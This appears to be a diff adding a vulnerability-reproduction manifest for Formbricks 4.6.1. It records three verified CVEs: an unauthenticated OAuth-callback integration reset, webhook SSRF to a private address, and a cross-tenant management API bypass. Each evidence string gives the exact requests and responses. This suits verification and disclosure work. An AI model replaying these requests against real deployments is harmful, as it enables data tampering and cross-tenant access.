@@ -1,0 +1,73 @@
+{
+  "schema": 1,
+  "software": "Formbricks",
+  "version": "4.6.1",
+  "image": {
+    "tag": "formbricks:4.6.1",
+    "digest": "sha256:8921a9688d69faf9886cd8ef902e4c91350eb6df1e1c36aab15db9e05b4b7e7c",
+    "role": "repro",
+    "tar_sha256": "011195909c4fa0bbda78f38e36940ccc678c1266256a696f106c6ba15cdaa793",
+    "tar_bytes": 817307648,
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 1701520278,
+      "after_bytes": 802889350,
+      "methods": [
+        "multi-stage-rebuild",
+        "clean-alpine-3.22-base",
+        "copy-only-runtime-tree",
+        "drop-upstream-duplicate-chown-layers",
+        "apk-no-cache",
+        "drop-docs-man-locale",
+        "drop-global-npm"
+      ],
+      "verified_digest": "sha256:8921a9688d69faf9886cd8ef902e4c91350eb6df1e1c36aab15db9e05b4b7e7c"
+    }
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-162538",
+      "verdict": "PASS",
+      "evidence": "unauthenticated GET /api/google-sheet/callback?state=cm5victimenv0000000000001 (no cookie/Authorization/code) -> HTTP 302 Location http://localhost:3000/environments/cm5victimenv0000000000001/workspace/integrations/google-sheets; victim googleSheets integration config before {email='victim-sheets@lab.example' key_present=True mappings=2 sheets=['CSAT Responses 2026', 'NPS Responses 2026']} -> after {email=None key_present=False mappings=0 sheets=[]}; controls: no-state HTTP 400 'Invalid environmentId' victim unchanged, unknown env HTTP 500 victim unchanged",
+      "verified_on": "sha256:8921a9688d69faf9886cd8ef902e4c91350eb6df1e1c36aab15db9e05b4b7e7c",
+      "verified_at": "2026-12-31T12:39:04Z",
+      "nonce": "RV-5b551e79e74687fe1c266a2e",
+      "poc": "poc/cve-2026-162538.py",
+      "pcap": "evidence/CVE-2026-162538.pcap",
+      "pcap_sha256": "36257117598d8a94687ae68fbce32787cfb323d0ba7e2663c0f9ef68a96382d1",
+      "pcap_packets": 32,
+      "title": "CVE-2026-162538 —— Formbricks 4.6.1 (< 4.7.0) Google Sheets OAuth 回调缺少认证，未授权按 state 重置他租户集成",
+      "report": "REPORT-CVE-2026-162538.md"
+    },
+    {
+      "id": "CVE-2026-162537",
+      "verdict": "PASS",
+      "evidence": "write-level Management API key created webhook url=http://172.17.0.1:19163/hook?env=cm5attackerenv0000000000001&tag=RV-f2ec40d5146de0ef040cbf33 (HTTP 201, no URL validation); public client response POST (HTTP 200) caused Formbricks pipeline to fetch that private URL: server-side POST from 172.17.0.9 to private 172.17.0.1:19163 (container's docker0 gateway); body event=responseCreated webhookId=cmybk23ns0001nv01w5et5gfb survey='Attacker Feedback' data={\"q1\": \"ssrf-leak-RV-f2ec40d5146de0ef040cbf33\"}; controls: unauth management API HTTP 401, victim-env response HTTP 200 produced no callback",
+      "verified_on": "sha256:8921a9688d69faf9886cd8ef902e4c91350eb6df1e1c36aab15db9e05b4b7e7c",
+      "verified_at": "2026-12-31T12:46:21Z",
+      "nonce": "RV-f2ec40d5146de0ef040cbf33",
+      "poc": "poc/cve-2026-162537.py",
+      "pcap": "evidence/CVE-2026-162537.pcap",
+      "pcap_sha256": "1fb20007ade106d64d2817908fcda7834d5e78ff050833e82bf22eaf6a731476",
+      "pcap_packets": 78,
+      "title": "CVE-2026-162537 —— Formbricks 4.6.1 (< 4.8.0) Webhook URL 缺少服务端校验导致服务端请求伪造（SSRF）",
+      "discovered_from": "CVE-2026-162538",
+      "report": "REPORT-CVE-2026-162537.md"
+    },
+    {
+      "id": "CVE-2026-162536",
+      "verdict": "PASS",
+      "evidence": "attacker Management API key (write) POST /api/v2/management/responses with displayId=cm5victimdisplay00000001 -> HTTP 201 response cmybk84hu0001qk01oyfgtztd; PUT /api/v2/management/responses/cmybk84hu0001qk01oyfgtztd with contactId=cm5victimcontact000000001 -> HTTP 200 response has contactId=cm5victimcontact000000001 displayId=cm5victimdisplay00000001 (attacker env cm5attackerenv0000000000001 linked to victim env cm5victimenv0000000000001 contact/display); controls: no API key HTTP 401, nonexistent displayId HTTP 500, nonexistent contactId HTTP 500 (contactId stayed null)",
+      "verified_on": "sha256:8921a9688d69faf9886cd8ef902e4c91350eb6df1e1c36aab15db9e05b4b7e7c",
+      "verified_at": "2026-12-31T12:49:46Z",
+      "nonce": "RV-b8879e8ac0d90f049ef64560",
+      "poc": "poc/cve-2026-162536.py",
+      "pcap": "evidence/CVE-2026-162536.pcap",
+      "pcap_sha256": "c625b73070fdf1ec3429cdb94c8834c41e1ac404a2ded5d7d1b7a45478f9aec2",
+      "pcap_packets": 106,
+      "title": "CVE-2026-162536 —— Formbricks 4.6.1 (< 5.4.0) v2 Management Responses API 跨租户授权绕过（contactId/displayId 外键未校验）",
+      "discovered_from": "CVE-2026-162538",
+      "report": "REPORT-CVE-2026-162536.md"
+    }
+  ]
+}
